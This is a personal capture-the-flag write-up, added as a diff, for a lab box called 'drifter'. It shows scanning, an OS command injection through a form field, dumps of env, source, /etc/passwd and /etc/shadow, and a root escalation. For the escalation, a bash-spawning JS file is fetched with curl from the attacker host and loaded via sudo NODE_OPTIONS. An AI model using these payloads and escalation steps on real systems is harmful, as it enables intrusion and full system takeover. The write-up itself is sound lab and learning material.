@@ -1,0 +1,284 @@
+DRIFTER FLAG(other, 2:system, env, root)
+
+# First I scan the ip and this is the result:
+$ sudo nmap -sS -Pn -p- -T4 10.0.1.1
+[sudo] password for darkglitch: 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-14 17:35 +0800
+Nmap scan report for 10.0.1.1
+Host is up (0.24s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT     STATE SERVICE
+1337/tcp open  waste
+
+# Then I bruteforce the URL and no available endpoint:
+$ ffuf -u http://10.0.1.1:1337/FUZZ \
+-w /usr/share/seclists/Discovery/Web-Content/common.txt 
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.0.1.1:1337/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/common.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+________________________________________________
+
+:: Progress: [4752/4752] :: Job [1/1] :: 167 req/sec :: Duration: [0:00:29] :: Errors: 0 ::
+
+
+# I confirmend this target is using a OS COMMAND INJECTION here is the request and response:
+REQUEST:
+POST /add HTTP/1.1
+Host: 10.0.1.1:1337
+Content-Length: 19
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36
+Origin: http://10.0.1.1:1337
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://10.0.1.1:1337/
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Connection: keep-alive
+
+vmname=%3Bwhoami%3B
+
+
+RESPONSE:
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: text/html; charset=utf-8
+Content-Length: 61
+ETag: W/"3d-HKsY4MPkJnXwITPI6Rr0x+4N0JM"
+Date: Mon, 14 Dec 2026 10:14:48 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"box":"ETSCTF\n","error":"/bin/sh: 1: vagrant: not found\n"}
+
+- Now I confirmed that there is have an nc so I use a reverse shell
+
+Then I found the flag in env and in the cli.js
+ETSCTF@drifter:/app$ env
+env
+SUPERVISOR_GROUP_NAME=uploader
+ENVFLAG_HASH=17feac6e6db18e8802710df5bb1980b651d69f47dcccc8921f3b3eb3b840bdfa
+HOSTNAME=drifter.echocity-f.com
+PWD=/app
+HOME=/root
+TERM=xterm
+SHLVL=3
+LC_CTYPE=C.UTF-8
+SUPERVISOR_PROCESS_NAME=uploader
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+ETSCTF_FLAG=ETSCTF_a8cc1a515dccd8e27c95c2c1b0eb9608
+DEBIAN_FRONTEND=noninteractive
+SUPERVISOR_ENABLED=1
+_=/usr/bin/env
+ETSCTF@drifter:/app$ ls
+ls
+cli.js	index.js  node_modules	package-lock.json  package.json  views
+ETSCTF@drifter:/app$ cat cli.js
+cat cli.js
+const vagrant = require("vagrant.js");
+var args = process.argv.slice(2);
+
+vagrant.boxAdd(args[0], "", function (boxArr, stderr) { console.log(JSON.stringify({box: boxArr, error: stderr})) });
+ETSCTF@drifter:/app$ cat index.js
+cat index.js
+const vagrant = require("vagrant.js");
+const express = require('express')
+const cluster = require('express-cluster');
+const bodyParser = require('body-parser');
+const _ = require('lodash');
+
+cluster(function (worker) {
+  var app = express();
+  const PORT = 1337
+  app.set('view engine', 'ejs');
+  app.use(bodyParser.json());
+  app.use(bodyParser.urlencoded({
+    extended: true
+  }));
+
+  app.get('/', (req, res) => {
+    res.render('pages/index');
+  })
+
+  app.post('/ETSCTF', (req, res) => {
+    res.send('ETSCTF_a9812950291d9926330d3a7f00ca70a1');
+  })
+
+  app.post('/add', async (req, res) => {
+    try {
+      if (!req.body.vmname) {
+        res.send({
+          status: false,
+          message: 'No VM name provider'
+        });
+      } else {
+        try {
+          vagrant.boxAdd(req.body.vmname, "", function (boxArr, stderr) { res.send(JSON.stringify({box: boxArr, error: stderr})) });
+        } catch (e) {
+          res.send(e.toString());
+        }
+      }
+    } catch (err) {
+      res.status(500).send(err);
+    }
+  });
+
+  return app.listen(PORT, function (err) {
+    if (err) console.log('myerr',err);
+    console.log("Server listening on PORT", PORT);
+  });
+}, { count: 5, verbose: true })
+ETSCTF@drifter:/app$ ls
+
+# And then in the /etc/passwd
+ETSCTF@drifter:/app$ cat /etc/passwd
+cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+ETSCTF:x:1000:65534:ETSCTF_2c66721ea793d1fb040822f272bfecb8:/home/ETSCTF:/bin/bash
+
+
+# Trying to access the root but failed:
+ETSCTF@drifter:/$ sudo -n /usr/bin/node /app/cli.js
+sudo -n /usr/bin/node /app/cli.js
+Error: Command failed: vagrant box add undefined 
+/bin/sh: 1: vagrant: not found
+
+    at ChildProcess.exithandler (child_process.js:308:12)
+    at ChildProcess.emit (events.js:314:20)
+    at maybeClose (internal/child_process.js:1022:16)
+    at Socket.<anonymous> (internal/child_process.js:444:11)
+    at Socket.emit (events.js:314:20)
+    at Pipe.<anonymous> (net.js:676:12) {
+  killed: false,
+  code: 127,
+  signal: null,
+  cmd: 'vagrant box add undefined '
+}
+{"box":"","error":"/bin/sh: 1: vagrant: not found\n"}
+ETSCTF@drifter:/$ id
+id
+uid=1000(ETSCTF) gid=65534(nogroup) groups=65534(nogroup)
+ETSCTF@drifter:/$ sudo -l
+sudo -l
+Matching Defaults entries for ETSCTF on drifter:
+    env_reset, mail_badpass
+
+User ETSCTF may run the following commands on drifter:
+    (ALL) SETENV: NOPASSWD: /usr/bin/node /app/cli.js
+ETSCTF@drifter:/$ udo
+
+# In writeup of others I copy it I create a new scipt for js:
+[darkglitch@archlinux ~]$ cd /tmp/
+[darkglitch@archlinux tmp]$ touch pwn.js
+[darkglitch@archlinux tmp]$ nano pwn.js 
+[darkglitch@archlinux tmp]$ python3 -m http.server 8000
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+10.0.1.1 - - [14/Dec/2026 22:12:33] "GET /pwn.js HTTP/1.1" 200 -
+^C
+Keyboard interrupt received, exiting.
+[darkglitch@archlinux tmp]$ cat pwn.js 
+require('child_process').spawnSync('/bin/bash', ['-i'], {stdio: 'inherit'});
+[darkglitch@archlinux tmp]$
+
+# And download it to the tmp of the server and execute it:
+ETSCTF@drifter:/tmp$ curl http://10.10.0.19/pwn.js -o pwn.js
+curl http://10.10.0.19/pwn.js -o pwn.js
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+  0     0    0     0    0     0      0      0 --:--:-- --:--:-- --:--:--     0
+curl: (7) Failed to connect to 10.10.0.19 port 80: Connection refused
+ETSCTF@drifter:/tmp$ ls
+ls
+ETSCTF@drifter:/tmp$ curl http://10.10.0.19:8000/pwn.js -o pwn.js
+curl http://10.10.0.19:8000/pwn.js -o pwn.js
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100    77  100    77    0     0    145      0 --:--:-- --:--:-- --:--:--   145
+ETSCTF@drifter:/tmp$ cd /app    
+cd /appp
+bash: cd: /appp: No such file or directory
+ETSCTF@drifter:/tmp$ cd /app
+cd /app
+ETSCTF@drifter:/app$ sudo NODE_OPTIONS="--require /tmp/pwn.js" /usr/bin/node /app/cli.js
+sudo NODE_OPTIONS="--require /tmp/pwn.js" /usr/bin/node /app/cli.js
+root@drifter:/app# whoami
+whoami
+root
+root@drifter:/app#
+- So now I am in root
+
+# And then I find the flag:
+root@drifter:/app# id
+id
+uid=0(root) gid=0(root) groups=0(root)
+root@drifter:/app# ls -la /root
+ls -la /root
+total 24
+drwx------ 1 root root 4096 Feb 14  2023 .
+drwxr-xr-x 1 root root 4096 Dec 14 09:32 ..
+drwxr-xr-x 3 root root 4096 Feb 14  2023 .ansible
+-rw-r--r-- 1 root root  571 Apr 10  2021 .bashrc
+drwxr-xr-x 3 root root 4096 Feb 14  2023 .npm
+-rw-r--r-- 1 root root  161 Jul  9  2019 .profile
+-rw-r--r-- 1 root root    0 Feb 14  2023 ETSCTF_9deef2767040d0e7f2d99a9a577df993
+root@drifter:/app# cat /etc/shadow
+cat /etc/shadow
+root:*:19184:0:99999:7:::
+daemon:*:19184:0:99999:7:::
+bin:*:19184:0:99999:7:::
+sys:*:19184:0:99999:7:::
+sync:*:19184:0:99999:7:::
+games:*:19184:0:99999:7:::
+man:*:19184:0:99999:7:::
+lp:*:19184:0:99999:7:::
+mail:*:19184:0:99999:7:::
+news:*:19184:0:99999:7:::
+uucp:*:19184:0:99999:7:::
+proxy:*:19184:0:99999:7:::
+www-data:*:19184:0:99999:7:::
+backup:*:19184:0:99999:7:::
+list:*:19184:0:99999:7:::
+irc:*:19184:0:99999:7:::
+gnats:*:19184:0:99999:7:::
+nobody:*:19184:0:99999:7:::
+_apt:*:19184:0:99999:7:::
+ETSCTF:ETSCTF_4fe546a7de67eada107a55825c8c1198:19402:0:99999:7:::
+root@drifter:/app# [ble: EOF]
+
+
+- Head SHOT
